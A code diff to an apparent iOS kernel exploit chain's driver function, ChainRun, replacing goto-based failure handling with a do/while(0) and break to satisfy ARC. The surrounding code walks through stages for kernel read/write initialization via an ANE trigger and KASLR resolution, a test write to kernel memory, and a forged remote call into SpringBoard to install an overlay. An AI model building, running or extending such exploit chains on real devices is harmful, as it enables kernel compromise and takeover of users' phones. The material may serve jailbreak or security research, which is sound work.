@@ -102,9 +102,8 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
         KRWInfo info = {0};
         KRWKernelLayout layout;
         memset(&layout, 0, sizeof(layout));
-        // Declared up front on purpose: under ARC a goto may not bypass the
-        // initialization of a __strong variable, so every strong local used
-        // below a goto has to be initialized before the first goto.
+        // Strong locals are initialized with the rest of the stage state so
+        // no control-flow jump can ever bypass their ARC initialization.
         NSString* rcError = nil;
         NSError* rcCallError = nil;
 
@@ -143,6 +142,12 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
              [NSString stringWithFormat:@"%@/%@ — static base %#llx, image %#llx bytes, scratch %#llx",
               machine, build, layout.staticKernelBase, layout.imageSize, layout.scratchBase]);
 
+        // Stages 2-6 run inside a do/while(0) so failure paths can `break`
+        // into the shared cleanup below. Forward `goto`s are not usable here:
+        // ARC rejects a goto that would cross initialized locals or block
+        // literals capturing them (clang: "jump enters lifetime of block
+        // which strongly captures a variable").
+        do {
         // -- Stage 2: KRW init (ANE trigger + KASLR resolution) --------------
         emit(ChainEventStageStarted, ChainStageKrwInit, @"initializing kernel read/write");
         initCalled = YES;
@@ -156,7 +161,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             emit(ChainEventStageSkipped, ChainStageKernelWrite, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
-            goto cleanup;
+            break;
         }
         sessionOK = YES;
         info = krw_info();
@@ -177,7 +182,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             emit(ChainEventStageSkipped, ChainStageKernelWrite, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
-            goto cleanup;
+            break;
         }
         readOK = YES;
         emit(ChainEventStagePassed, ChainStageKernelRead,
@@ -192,7 +197,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             emit(ChainEventStageFailed, ChainStageKernelWrite, @"scratch cell address derivation failed");
             emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
-            goto cleanup;
+            break;
         }
         uint64_t original = 0;
         int rr = krw_kreadbuf(scratchBase, &original, sizeof(original));
@@ -201,7 +206,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
                  [NSString stringWithFormat:@"scratch read failed: status=%d error=%@", rr, krw_last_error()]);
             emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
-            goto cleanup;
+            break;
         }
         emit(ChainEventLog, ChainStageKernelWrite,
              [NSString stringWithFormat:@"cell %#llx holds %#llx", scratchBase, original]);
@@ -214,7 +219,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
                   w, rr2, readback, krw_last_error()]);
             emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
-            goto cleanup;
+            break;
         }
         int w2 = krw_kwrite64(scratchBase, original); // restore the cell
         uint64_t restored = 0;
@@ -225,7 +230,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
                   w2, rr3, restored, original]);
             emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
-            goto cleanup;
+            break;
         }
         writeOK = YES;
         emit(ChainEventStagePassed, ChainStageKernelWrite,
@@ -244,7 +249,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             emit(ChainEventStageFailed, ChainStageOverlay,
                  [NSString stringWithFormat:@"target resolution failed: %@", rcError ?: @"unknown error"]);
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
-            goto cleanup;
+            break;
         }
         emit(ChainEventLog, ChainStageOverlay, @"SpringBoard resolved; forging dispatch for overlay install");
         BOOL rcOK = krw_duo_remote_call(^(NSString* line) {
@@ -257,7 +262,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             }
             emit(ChainEventStageFailed, ChainStageOverlay, note);
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
-            goto cleanup;
+            break;
         }
         overlayOK = YES;
         emit(ChainEventStagePassed, ChainStageOverlay,
@@ -280,8 +285,8 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
                   machine, build]);
         }
         sptmHalted = YES;
+        } while (0);
 
-    cleanup:
         // -- Stage 7: cleanup -------------------------------------------------
         if (!initCalled) {
             // Unreachable: every initCalled == NO path above returns early.
